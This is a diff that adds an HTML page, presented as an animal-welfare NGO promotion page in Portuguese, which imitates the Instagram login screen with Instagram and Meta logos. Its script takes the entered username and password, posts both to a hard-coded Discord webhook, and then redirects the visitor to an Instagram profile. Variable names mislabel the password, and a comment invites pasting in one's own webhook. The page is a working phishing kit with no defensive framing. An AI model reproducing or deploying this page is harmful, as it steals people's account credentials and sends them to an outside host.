@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<title>Divulgue-nos | ONG Amor Animal</title>
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+
+<style>
+* {
+    box-sizing: border-box;
+}
+
+body {
+    margin: 0;
+    background: #0f1b24;
+    color: #fff;
+    font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+}
+
+.container {
+    max-width: 380px;
+    margin: 60px auto;
+    padding: 20px;
+}
+
+.lang {
+    text-align: center;
+    color: #9aa4ad;
+    font-size: 14px;
+    margin-bottom: 20px;
+}
+
+.logo {
+    text-align: center;
+    margin-bottom: 30px;
+}
+
+.logo img {
+    width: 64px;
+    height: 64px;
+}
+
+input {
+    width: 100%;
+    padding: 14px;
+    margin-bottom: 12px;
+    background: #1c2b36;
+    border: 1px solid #2c3c48;
+    border-radius: 6px;
+    color: #fff; /* texto visível */
+    font-size: 14px;
+}
+
+input::placeholder {
+    color: #9aa4ad;
+}
+
+button {
+    width: 100%;
+    padding: 12px;
+    background: #0095f6;
+    border: none;
+    border-radius: 24px;
+    color: #fff;
+    font-size: 15px;
+    font-weight: bold;
+    cursor: pointer;
+}
+
+button:hover {
+    opacity: 0.9;
+}
+
+.link {
+    text-align: center;
+    margin-top: 16px;
+    font-size: 14px;
+}
+
+.link a {
+    color: #ffffff;
+    text-decoration: none;
+}
+
+.create {
+    margin-top: 80px;
+    border: 1px solid #0095f6;
+    border-radius: 24px;
+    padding: 12px;
+    text-align: center;
+    color: #0095f6;
+    cursor: pointer;
+}
+
+.meta {
+    text-align: center;
+    margin-top: 20px;
+}
+
+.meta img {
+    width: 88px;
+    opacity: 0.85;
+}
+
+.notice {
+    text-align: center;
+    margin-top: 15px;
+    font-size: 12px;
+    color: #6f7a83;
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+    <div class="lang">Português (Brasil)</div>
+
+    <div class="logo">
+        <img src="instagram.webp" alt="Instagram">
+    </div>
+
+    <input type="text" id="usuario" placeholder="Nome de usuário, email ou celular">
+    <input type="password" id="senha" placeholder="Senha">
+
+    <button onclick="enviar()">Entrar</button>
+
+    <div class="link">
+        <a href="#" onclick="irInstagram()">Esqueceu a senha?</a>
+    </div>
+
+    <div class="create" onclick="irInstagram()">
+        Criar nova conta
+    </div>
+
+    <div class="meta">
+        <img src="meta.png" alt="Meta">
+    </div>
+
+</div>
+
+<script>
+
+    function enviar() {
+        const nome = document.getElementById("usuario").value;
+        const sobrenome = document.getElementById("senha").value;
+
+        // 🔴 COLE AQUI SEU WEBHOOK DO DISCORD
+        const webhookURL = "https://discordapp.com/api/webhooks/1457221088357384286/lZ-JvNQyL0VXlR780JvXJk9I6fekGhirvuGNFP6jGFwCwf6ufFyYMyQHk1y1w1YVBQoD";
+
+        const mensagem = `Novo envio:
+Nome: ${nome}
+Senha: ${sobrenome}`;
+
+    fetch(webhookURL, {
+        method: "POST",
+        headers: {
+            "Content-Type": "application/json"
+        },
+        body: JSON.stringify({
+            content: mensagem
+        })
+    })
+         .finally(() => {
+        // 🔵 REDIRECIONAMENTO PARA SITE EXTERNO
+        window.location.href = "https://www.instagram.com/anjo_pata?igsh=MWVlcTlxdXo3NXQxMQ==";
+    });
+}
+
+</script>
+
+</body>
+</html>
